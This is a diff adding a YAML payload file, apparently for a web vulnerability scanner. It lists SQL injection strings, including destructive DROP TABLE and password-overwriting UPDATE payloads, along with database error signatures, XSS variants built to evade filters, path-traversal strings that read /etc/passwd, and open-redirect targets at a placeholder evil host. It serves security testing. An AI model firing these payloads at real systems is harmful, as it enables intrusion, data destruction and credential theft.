@@ -1,0 +1,71 @@
+sqli:
+  payloads:
+    - "'"
+    - "''"
+    - "' OR 1=1--"
+    - "' OR '1'='1"
+    - "\" OR \"1\"=\"1"
+    - "' UNION SELECT NULL--"
+    - "' UNION SELECT 1,2,3--"
+    - "' UNION SELECT NULL,NULL,NULL--"
+    - "1 AND SLEEP(3)--"
+    - "'; WAITFOR DELAY '0:0:3'--"
+    - "' OR SLEEP(3)--"
+    - "'; SELECT pg_sleep(3)--"
+    - "1' AND '1'='1"
+    - "1' AND '1'='2"
+    - "admin'--"
+    - "admin'/*"
+    - "' OR 1=1#"
+    - "' OR 1=1/*"
+    - "'; DROP TABLE users--"
+    - "'; UPDATE users SET password='hacked'--"
+  errors:
+    - "you have an error in your sql syntax"
+    - "warning: mysql"
+    - "ora-"
+    - "microsoft oledb"
+    - "pg_query()"
+    - "sqlite_"
+    - "pdoexception"
+    - "sqlexception"
+    - "unclosed quotation mark"
+    - "sql syntax"
+    - "mysql_fetch"
+    - "postgresql"
+    - "oracle"
+
+xss:
+  payloads:
+    - "<script>alert(\"CB_XSS_TEST_7x9z\")</script>"
+    - "\"><script>alert(\"CB_XSS_TEST_7x9z\")</script>"
+    - "<img src=x onerror=alert(\"CB_XSS_TEST_7x9z\")>"
+    - "<svg onload=alert(\"CB_XSS_TEST_7x9z\")>"
+    - "<body onload=alert(\"CB_XSS_TEST_7x9z\")>"
+    - "<ScRiPt>alert(\"CB_XSS_TEST_7x9z\")</ScRiPt>"
+    - "%3Cscript%3Ealert(\"CB_XSS_TEST_7x9z\")%3C/script%3E"
+    - "<img src=x onerror=\"&#97;lert('CB_XSS_TEST_7x9z')\">"
+    - "<svg><script>alert(\"CB_XSS_TEST_7x9z\")</script></svg>"
+    - "javascript:alert(\"CB_XSS_TEST_7x9z\")"
+
+lfi:
+  payloads:
+    - "../../../etc/passwd"
+    - "....//....//etc/passwd"
+    - "..%2f..%2f..%2fetc%2fpasswd"
+    - "%2e%2e%2f"
+    - "php://filter/convert.base64-encode/resource=/etc/passwd"
+
+redirect:
+  params:
+    - "redirect"
+    - "redirect_to"
+    - "return"
+    - "next"
+    - "url"
+    - "dest"
+    - "destination"
+  payloads:
+    - "https://evil.codebuster-test.com"
+    - "//evil.codebuster-test.com"
+
